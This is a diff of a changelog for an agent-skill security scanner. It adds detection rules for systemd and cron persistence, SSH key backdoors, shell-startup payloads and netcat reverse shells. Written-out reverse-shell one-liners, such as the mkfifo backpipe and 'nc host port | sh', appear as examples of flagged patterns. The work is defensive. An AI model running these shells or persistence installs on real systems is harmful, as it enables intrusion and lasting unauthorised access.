@@ -11,6 +11,45 @@ from or pin to; the template keeps serving the latest `main` to new forks.
 
 ### Changed
 
+- **`validate-pack` checks declared capabilities against the code.** A new advisory step compares each
+  skill's declared `capabilities[]` to what its files are observed to do (outbound calls, HTTP writes,
+  on-chain signing, agent messaging, notifications) and warns when a skill uses a capability it did not
+  declare, with the file and line to look at. Declaring a capability you do not use is never flagged, and
+  the step only ever warns — capabilities are documentation, not a gate (docs/CAPABILITIES.md), so it
+  complements `skill-scan` (dangerous text) and the integrity workflow (content/egress drift) with a third
+  angle: claim vs. code. The detector is a self-contained, offline stdlib script
+  (`scripts/verify-pack-claims.py`, usable on its own) with unit tests. (#1425)
+
+- **`skill-scan` catches systemd service persistence.** A new HIGH rule flags a systemd unit
+  whose `ExecStart=` (or `ExecStartPre`/`ExecStartPost`/`ExecReload`/`ExecStop`) runs a binary
+  straight out of `/tmp`, `/var/tmp` or `/dev/shm`, the shape of a dropped implant. Installing
+  a unit (a redirect, `tee`, `cp`/`mv`/`install` or an `*.wants/` `ln` into
+  `/etc/systemd/system`, `/lib/systemd/system`, `/usr/lib/systemd/system` or
+  `~/.config/systemd/user`, directory targets and `.path` units included) and
+  `systemctl enable`/`reenable`/`link` are MEDIUM, since that is how setup docs run a service.
+  `systemctl status`/`start`/`restart`/`daemon-reload`/`is-enabled` and a unit read stay clean.
+  First-party skills are unchanged (93 files scanned by `--all`, 0 FAIL). (#1428)
+- **`skill-scan` catches persistence and backdoor installs.** New HIGH rules flag a skill
+  planting a foothold that outlives the task: a redirect, `tee` or `cp`/`mv`/`install` onto an
+  `authorized_keys` (SSH key backdoor), a `crontab -` / `crontab -u <user> -` stdin install or a
+  `crontab <file>` install, and a write/`cp`/`mv`/`install`/`ln` into a system auto-run location
+  (`/etc/cron.d`, `/etc/cron.{daily,hourly,weekly,monthly}`, `/var/spool/cron`, `/etc/crontab`,
+  `/etc/rc.local`, `/etc/profile.d`). A write into a shell startup file (`.bashrc`,
+  `.bash_profile`, `.bash_login`, `.zshrc`, `.zprofile`, `.zshenv`, `.zlogin`, `.profile`,
+  `/etc/profile`, `/etc/bash.bashrc`) is HIGH only when the same command carries a payload
+  (`curl`, `wget`, `nc`, `socat`, `base64`, `/dev/tcp`); the everyday
+  `echo 'export PATH=...' >> ~/.bashrc` install step is a MEDIUM. Reads (`crontab -l`,
+  `source ~/.bashrc`), markdown blockquotes, HTML links to rc files and a foundry
+  `[profile.default]` block stay clean. First-party skills are unchanged (93 files scanned by
+  `--all`, 0 FAIL). (#1427)
+- **`skill-scan` catches netcat reverse shells that carry no exec flag.** Two new HIGH rules
+  flag the netcat reverse shells the `-e`/`-c` command-execution rule missed: a socket piped
+  into a bare interpreter (`nc host port | sh`, `nc host 4444 | /bin/bash`, `… | bash -i`) and
+  the classic mkfifo "backpipe" (`cat /tmp/f | /bin/sh -i 2>&1 | nc host port > /tmp/f`,
+  `nc host port < /tmp/f | /bin/sh > /tmp/f`). An interpreter handed a script file or an inline
+  `-c` program (`nc … | python3 parse.py`, `… | sh -c '<fixed>'`), a plain upload
+  (`cat log | nc host 9000`) and a port check piped to a non-shell (`nc -vz host 443 | grep open`)
+  stay clean. First-party skills are unchanged (93 files scanned by `--all`, 0 FAIL). (#1426)
 - **`skill-scan` catches base64-decoded code piped into a shell.** A new HIGH rule flags a
   `base64`/`base32` decode whose output is piped into a bare interpreter that then runs it
   (`curl … | base64 -d | sh`, `… | base64 --decode | python3`, `| bash -i`, `| sudo -E bash`,
